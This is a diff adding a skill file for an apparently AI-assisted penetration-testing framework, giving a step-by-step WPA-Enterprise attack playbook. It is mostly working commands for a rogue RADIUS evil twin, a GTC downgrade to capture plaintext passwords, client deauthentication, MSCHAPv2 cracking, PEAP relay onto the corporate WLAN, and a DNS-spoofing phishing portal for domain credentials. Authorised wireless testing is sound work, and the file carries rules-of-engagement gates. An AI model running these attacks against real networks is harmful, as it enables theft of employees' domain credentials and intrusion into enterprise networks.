@@ -1,0 +1,181 @@
+---
+name: "WPA-Enterprise / 802.1X / EAP"
+description: "WPA/WPA2/WPA3-Enterprise (802.1X/EAP) rogue-RADIUS evil-twin for MSCHAPv2 capture, GTC downgrade, and PEAP relay. MSCHAPv2 capture equals a NetNTLM hash — the primary wireless on-ramp to Active Directory."
+roe_tier: operator-go
+version: "1.0.0"
+---
+
+> Ported from Decepticon v2.2.2 (BitterSecurity, Apache-2.0) and modified for Oddjob. See LICENSE-THIRD-PARTY. Commands here are run by the operator from an authorised testing host: Ghosts run only their own task kinds. Record results in Oddjob (add_finding, add_logbook_entry). Stay inside scope and the rules of engagement.
+
+# WPA-Enterprise / 802.1X / EAP
+
+> MSCHAPv2 over PEAP/EAP-TTLS is the dominant enterprise Wi-Fi
+> credential type in corporate environments. A captured
+> challenge/response is directly equivalent to a NetNTLMv1/v2 hash.
+> Crack it and you have a domain account; relay it and you may gain
+> network access without cracking at all.
+
+## Prerequisites
+
+- Monitor-mode + injection-capable adapter; second adapter optional
+  (for deauth while rogue AP is running on first).
+- Tools: `eaphammer`, `hostapd-wpe` (hostapd with WPE patch),
+  `asleap`, `hashcat`, `john`.
+- Rogue AP requires a valid TLS cert (self-signed or Let's Encrypt
+  clone). eaphammer ships a cert generator.
+- RoE gate: evil-twin AP requires `permitted_actions: evil_twin` AND
+  `permitted_actions: rogue_radius` in the rules of engagement. Check
+  `iw reg get` before activating any TX.
+
+## Step 1 — EAP method recon
+
+Identify the EAP method(s) in use before standing up the rogue AP:
+
+```bash
+# Passive capture of EAP Identity + EAP method negotiation
+sudo airodump-ng -c <CHANNEL> --bssid <BSSID> -w /tmp/eap_recon \
+    --output-format pcap <mon-iface>
+
+# Extract EAP type from the capture
+tshark -r /tmp/eap_recon-01.cap -Y "eap" \
+    -T fields -e wlan.sa -e eap.identity -e eap.type 2>/dev/null | head -20
+
+# EAP types: 25=PEAP, 21=EAP-TTLS, 13=EAP-TLS, 43=EAP-FAST, 6=GTC
+```
+
+```bash
+# Check client TLS validation posture (Android / Linux common misconfiguration)
+# Look for EAP-TTLS or PEAP with no CA configured — the wpa_supplicant
+# "phase2" credential accepts any server cert by default on many distros.
+# Detection: if client completes TLS handshake with a self-signed cert
+# on your rogue AP → validation not enforced → capture succeeds.
+```
+
+## Step 2A — Rogue RADIUS with eaphammer (recommended)
+
+```bash
+# 1. Generate a rogue cert matching the target org domain
+python3 eaphammer --cert-wizard
+
+# 2. Stand up rogue Enterprise AP targeting PEAP-MSCHAPv2
+#    Replace <SSID> with the exact target SSID.
+python3 eaphammer -i <iface> \
+    --channel <CHANNEL> \
+    --auth wpa-eap \
+    --essid "<SSID>" \
+    --creds \
+    --negotiate gtc-downgrade
+
+# --negotiate gtc-downgrade forces EAP-GTC instead of MSCHAPv2 on
+# clients that would otherwise validate the server cert. GTC sends
+# the password in plaintext inside the TLS tunnel.
+
+# 3. On MSCHAPv2 capture, eaphammer prints:
+#    [+] Captured EAP identity: DOMAIN\username
+#    [+] MSCHAPv2 challenge: aabbccdd...
+#    [+] MSCHAPv2 response: 00112233...
+# Save to ./evidence/wireless/eap_<bssid>.txt
+```
+
+## Step 2B — hostapd-wpe (alternative, wider EAP-type support)
+
+```bash
+# 1. Configure /etc/hostapd-wpe/hostapd-wpe.conf:
+#    interface=<iface>
+#    ssid=<TARGET_SSID>
+#    channel=<CHANNEL>
+#    eap_user_file=/etc/hostapd-wpe/hostapd-wpe.eap_user
+
+# 2. Launch
+sudo hostapd-wpe /etc/hostapd-wpe/hostapd-wpe.conf
+
+# 3. WPE logs to stdout:
+#    wpe: identity: DOMAIN\user
+#    wpe: challenge: 7a8b9c...
+#    wpe: response: 001122...
+```
+
+## Step 3 — Optional: drive client association via deauth
+
+```bash
+# If clients are stubbornly staying on the legitimate AP, deauth
+# them to trigger reassociation to the rogue AP.
+# Requires permitted_actions: deauth_for_handshake_capture in RoE.
+sudo aireplay-ng --deauth 1 -a <LEGIT_BSSID> -c <CLIENT_MAC> <mon-iface>
+```
+
+## Step 4A — Offline crack (MSCHAPv2)
+
+```bash
+# asleap: fast MSCHAPv2 cracker against dictionary
+asleap -C <challenge_hex> -R <response_hex> \
+    -W /usr/share/wordlists/rockyou.txt
+```
+
+## Step 4B — PEAP relay (network access without cracking)
+
+When the password is complex and unlikely to crack in engagement
+timeframe, relay the MSCHAPv2 exchange to gain Wi-Fi network access:
+
+```bash
+# hostapd-mana (full MANA attack) + wpa_sycophant for PEAP relay
+# wpa_sycophant relays the EAP exchange upstream to the legit RADIUS,
+# completing auth and granting the attacker network access.
+
+# 1. Start wpa_sycophant pointing at the legitimate AP
+sudo python3 wpa_sycophant.py -c wpa_sycophant.conf \
+    --interface <second-iface>
+
+# 2. Start rogue AP with berate_ap (hostapd-mana variant)
+sudo berate_ap --mana --mana-credout /tmp/mana_creds.txt \
+    <iface> <upstream-iface> "<SSID>"
+
+# Result: attacker AP completes EAP auth by proxying to the real
+# RADIUS; attacker device gets a valid IP on the enterprise WLAN.
+```
+
+## Step 5 — Hostile portal AD credential capture
+
+```bash
+# After MITM network access, redirect HTTP traffic to a phishing page
+# that mimics the corporate SSO/OWA/VPN login.
+# Use bettercap + dns.spoof + http.proxy for transparent MITM:
+sudo bettercap -iface <client-bridge-iface> \
+    -eval "net.probe on; dns.spoof on; http.proxy on"
+# Configure http.proxy to inject credential-capture page.
+# Captured creds stored to ./evidence/wireless/portal_creds.txt
+```
+
+## Evidence
+
+```python
+# record this in Oddjob: add_finding or record_fact
+
+# record this in Oddjob: add_finding or record_fact
+```
+
+## ZFP
+
+1. eaphammer / hostapd-wpe console output showing captured identity + challenge/response.
+2. `asleap` or `hashcat --show` output proving password crack (if successful).
+3. For relay path: `ip addr` output showing IP assignment on the enterprise WLAN.
+
+## RoE gate
+
+```
+HARD STOP: rogue RADIUS AP requires ALL of:
+  the permitted actions in the rules of engagement contains "evil_twin"
+  the permitted actions in the rules of engagement contains "rogue_radius"
+  regulatory domain TX authorized for the target channel
+  No public airspace without explicit operator approval in session
+```
+
+## References
+
+- eaphammer: github.com/s0lst1c3/eaphammer
+- hostapd-wpe: github.com/OpenSecurityResearch/hostapd-wpe
+- wpa_sycophant: github.com/sensepost/wpa_sycophant
+- asleap: github.com/joswr1ght/asleap
+- `offensive-active-directory` skill — post-foothold NTLM relay once creds land.
+- `evil-twin-karma` skill — general rogue AP setup mechanics.
+- `deauth-pmf` skill — targeted deauth for client coercion.
